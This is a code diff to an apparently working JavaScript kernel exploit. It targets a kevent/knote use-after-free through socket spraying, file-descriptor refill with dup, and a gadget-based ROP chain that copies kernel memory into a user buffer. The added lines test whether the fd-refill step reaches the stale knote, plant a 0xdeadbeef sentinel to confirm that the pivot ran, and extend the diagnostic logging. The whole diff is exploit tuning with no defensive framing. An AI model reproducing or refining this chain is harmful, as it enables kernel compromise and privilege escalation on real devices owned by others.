@@ -511,6 +511,25 @@ function shooter(gad) {
     this.window = t1 - t0;
     this.batched = batch;
     this.sprayed = socks.length;
+    /* A/B the fd-number refill. Without a live file at the closed watched
+       number the second kevent cannot reach the stale knote (EBADF, -1); with
+       a dup() back into that number it can. Odd attempts refill, even attempts
+       do not, so one run reports both shapes. */
+    const doRefill = (unit % 2) === 1;
+    let refilled = -1;
+    if (doRefill) {
+      for (let i = 0; i < TUNE.spare; i++) {
+        const d = sc(S.dup, pipeR).i32;
+        if (d < 0) break;
+        if (i === 0) refilled = d;
+        this.devs.push(d);
+      }
+      say("    [take] step 5: refill watched fd=" + refilled
+          + " (watched was " + doomed + ")");
+    } else {
+      say("    [take] step 5: no refill (watched fd " + doomed + " left closed)");
+    }
+    STATE.take.refill = refilled;
     /* Probe before the spare dups: the first spare would otherwise reuse the
        closed doomed fd and make arm() look healthy again. */
     const r = arm();
@@ -1202,11 +1221,23 @@ async function attempt(ctx, opts) {
   } else {
     const win = alloc(TUNE.window + 16);
     wipe(win, TUNE.window + 16);
+    /* Witness for the pivot: the first chain step stores rax into user memory.
+       If it still reads the sentinel after the shot, the hijacked knote was
+       never traversed and the empty window is a trigger problem, not a
+       memcpy problem. If it reads 0 the chain ran but lost the source. */
+    const pivot = alloc(16);
+    const PIVOT_MAGIC = v(0xdeadbeef, 0xdeadbeef);
+    pokeAt(pivot, 0, PIVOT_MAGIC);
 
     const r = shot.take(function (c) {
+      c.save_rax(pivot.at);
       c.gad("rcx"); c.num(14); c.gad("shr"); c.gad("shl");
       c.grab(win.at, TUNE.window);
     });
+    const piv = qAt(pivot, 0);
+    const pivRan = !same(piv, PIVOT_MAGIC);
+    STATE.pivot = pivRan ? piv : null;
+    say("[1] pivot rax=" + (pivRan ? text(piv) : "never ran (knote not traversed)"));
     STATE.take.r = r;
     STATE.take.why = shot.why;
 
@@ -1813,7 +1844,9 @@ function diagSummary() {
   say("doomed=" + (t.doomed == null ? "?" : t.doomed)
       + " q=" + (t.q == null ? "?" : t.q)
       + " armed=" + (t.armed == null ? "?" : t.armed)
-      + " post=" + (t.r == null ? "?" : t.r));
+      + " post=" + (t.r == null ? "?" : t.r)
+      + " refill=" + (t.refill == null ? "?" : t.refill));
+  say("pivot=" + (STATE.pivot ? text(STATE.pivot) : "never-ran"));
   say("setsockopt=" + (t.sopt == null ? "?" : ("rv=" + t.sopt + " errno=" + t.soptErrno))
       + " sprayed=" + (t.sprayed == null ? "?" : t.sprayed)
       + " window=" + (t.window == null ? "?" : t.window)
